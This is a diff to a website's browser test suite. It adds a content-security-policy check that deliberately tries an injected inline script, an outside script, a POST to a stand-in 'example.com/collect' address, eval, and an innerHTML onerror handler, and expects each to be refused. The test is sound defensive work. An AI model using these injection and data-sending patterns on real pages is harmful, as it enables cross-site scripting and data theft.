@@ -72,6 +72,7 @@ var shot = async function (page, name) {
   await page.screenshot({ path: path.join(SHOTS, name.replace(/[^a-z0-9]+/gi, "-").replace(/^-|-$/g, "").toLowerCase() + ".png"), animations: PICTURES ? "disabled" : "allow" });
 };
 var check = function (name, fn) { checks.push({ name: name, fn: fn }); };
+var refused = {};
 
 /* Open a browser tab of the given size. Options: scheme ("light" or "dark"), date, locked (keep the
    phone's lock screen up), still (the visitor asked for reduced motion), noScript (scripts turned off),
@@ -90,6 +91,9 @@ var open = async function (size, o) {
     return form.answer === "error" ? route.fulfill({ status: 500, contentType: "application/json", body: '{"error":"no"}' }) : route.abort();
   });
   if (o.drop) await ctx.route(function (url) { return url.origin === BASE && url.pathname.indexOf(o.drop) !== -1; }, function (route) { return route.abort(); });
+  /* Anything the content security policy refuses, on any page in any check, is gathered and reported at the end */
+  await ctx.exposeBinding("__refused", function (src, what) { refused[what] = (refused[what] || 0) + 1; });
+  await ctx.addInitScript(function () { document.addEventListener("securitypolicyviolation", function (e) { if (window.__expectRefusals) return; try { window.__refused(e.effectiveDirective + " refused " + (e.blockedURI || "inline") + " on " + location.pathname + (e.sample ? " (" + e.sample.slice(0, 60) + ")" : "")); } catch (err) {} }); });
   var page = await ctx.newPage(), errors = [];
   page.on("pageerror", function (e) { errors.push("script error: " + e.message); });
   page.on("console", function (m) { if (m.type() === "error" && !/Failed to load resource|net::ERR/.test(m.text())) errors.push("console: " + m.text()); });
@@ -1290,6 +1294,26 @@ check("design: the viewer steps to the next and the previous piece, by button an
   await s.close();
 });
 
+check("content security policy: a script slipped into a page, a request to somewhere else, and a script written into a tag are all refused", async function (t) {
+  var s = await open("computer"); await s.go("index.html"); await s.page.waitForTimeout(600);
+  var r = await s.page.evaluate(async function () {
+    window.__expectRefusals = true;
+    var out = {}, wait = function (ms) { return new Promise(function (ok) { setTimeout(ok, ms); }); };
+    var inl = document.createElement("script"); inl.textContent = "window.__ran = 1"; document.head.appendChild(inl); out.inline = window.__ran ? "ran" : "refused";
+    out.outside = await new Promise(function (ok) { var x = document.createElement("script"); x.src = "https://example.com/x.js"; x.onload = function () { ok("loaded"); }; x.onerror = function () { ok("refused"); }; document.head.appendChild(x); });
+    try { await fetch("https://example.com/collect", { method: "POST", body: "x" }); out.send = "sent"; } catch (e) { out.send = "refused"; }
+    try { (0, eval)("1"); out.evaluated = "ran"; } catch (e) { out.evaluated = "refused"; }
+    var d = document.createElement("div"); d.innerHTML = '<img src="assets/img/not-a-page.png" onerror="window.__handled = 1">'; document.body.appendChild(d); await wait(400); out.handler = window.__handled ? "ran" : "refused";
+    out.stillScripted = document.documentElement.className;
+    return out;
+  });
+  ["inline", "outside", "send", "evaluated", "handler"].forEach(function (k) { t.ok(r[k] === "refused", "the policy should refuse this and did not: " + k + " " + r[k]); });
+  t.ok(/\bjs\b/.test(r.stillScripted), "a refused outside script should not put the page into its plain form: " + r.stillScripted);
+  var meta = await s.page.evaluate(function () { var m = document.querySelector('meta[http-equiv="Content-Security-Policy"]'); return m ? m.content : ""; });
+  t.ok(/script-src 'self' 'sha256-[A-Za-z0-9+/=]+'(;|$)/.test(meta) && !/script-src[^;]*unsafe/.test(meta), "scripts should be limited to this site's files and the one script in the head: " + meta);
+  await s.close();
+});
+
 check("phone: lock screen", async function (t) {
   var s = await open("phone", { locked: true }); await s.go("index.html");
   var locked = function () { return s.page.evaluate(function () { return document.body.classList.contains("locked"); }); };
@@ -1682,6 +1706,12 @@ check("offline: the site opens with no signal", async function (t) {
   var pool = []; for (var w = 0; w < Math.min(JOBS, todo.length || 1); w++) pool.push(worker());
   await Promise.all(pool);
   await browser.close(); server.close();
+  /* Anything the content security policy refused, anywhere in the run */
+  var refusals = Object.keys(refused);
+  if (!only || refusals.length) {
+    console.log((refusals.length ? "FAIL  " : "ok    ") + "content security policy: the browser refused nothing the site asked for");
+    refusals.forEach(function (r) { console.log("      " + r + (refused[r] > 1 ? " (" + refused[r] + " times)" : "")); failures.push("content security policy: " + r); });
+  }
   if (SHOTS) console.log("\nPictures saved in tests/browser/shots/ (" + fs.readdirSync(SHOTS).length + ").");
   console.log("\n" + ran + " checks in " + Math.round((Date.now() - began) / 1000) + " seconds. " + (failures.length ? failures.length + " problem" + (failures.length === 1 ? "" : "s") + " to fix." : "Everything passes."));
   process.exit(failures.length ? 1 : 0);
